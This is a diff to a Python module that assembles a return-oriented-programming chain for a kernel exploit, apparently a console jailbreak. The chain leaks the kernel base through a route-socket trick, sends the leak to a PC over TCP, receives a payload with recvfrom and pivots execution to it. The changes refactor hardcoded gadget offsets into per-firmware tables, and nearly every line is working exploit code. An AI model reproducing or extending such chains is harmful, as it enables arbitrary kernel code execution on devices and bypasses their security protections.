@@ -1,9 +1,9 @@
 """KASLR leak: route socket trick to leak kernel base, then load payload."""
-from rop import *
+from rop import Rop, AF_ROUTE, SOCK_RAW, build_rtm_get
 
 
 def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest,
-                     payload_size):
+                     payload_size, fw=None):
     """KASLR leak → send leak to PC → recvfrom payload → pivot to it.
 
     conn_fd_addr: where the exploit stored the TCP conn_fd (BUF+0x1000).
@@ -12,7 +12,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest,
     Uses recvfrom with MSG_WAITALL to reliably receive the full payload
     even over Wi-Fi. Must fit in 1280 bytes.
     """
-    r = Rop(N, LC, LK_base, base)
+    r = Rop(N, LC, LK_base, base, fw=fw)
 
     # ── Route socket via raw LK_SOCKET syscall ──
     # LK_SOCKET(domain, type, proto) — 3 args only, no Sony wrapper
@@ -46,19 +46,19 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest,
     # sendnotif("KASLR OK")
     notif1 = r.pos() + 8
     r.pop_rdi(0)
-    r.call_n(N_SENDNOTIF)
+    r.call_n(r.fw.sn['sendnotif'])
 
     # ── memcpy conn_fd → tcp_write fd slot ──
     r.nop()  # align memcpy to even index
     mcpy1_dst = r.pos() + 8
     r.set_args(0, conn_fd_addr, 8)
-    r.call_n(N_PLT_MEMCPY)
+    r.call_n(r.fw.sn['plt_memcpy'])
 
     # ── memcpy conn_fd → tcp_read fd slot ──
     r.nop()
     mcpy2_dst = r.pos() + 8
     r.set_args(0, conn_fd_addr, 8)
-    r.call_n(N_PLT_MEMCPY)
+    r.call_n(r.fw.sn['plt_memcpy'])
 
     # ── write(conn_fd, rtm_buf, 0x1EF) → send full leak buffer to PC ──
     tcp_w_fd = r.target()
@@ -79,7 +79,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest,
     r.pop_rax(SYS_RECVFROM)
     tcp_r_fd = r.target()
     r.pop_rdi(0)              # fd (patched by memcpy2)
-    if LC_POP_RDX is None:
+    if r.fw.lc.get('pop_rdx') is None:
         r.pop_rdx(payload_size)
         rsi_recv = r.pos() + 8
         r.pop_rsi(0)          # → payload_dest (patched below)
@@ -88,7 +88,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest,
         r.pop_rsi(0)          # → payload_dest (patched below)
         r.pop_rdx(payload_size)
     r.pop_rcx(MSG_WAITALL)
-    r.qw(LK_base + LK['clean_syscall'])
+    r.qw(LK_base + r.fw.lk['clean_syscall'])
 
     # pivot to payload
     pivot_base = r.pos() + 8
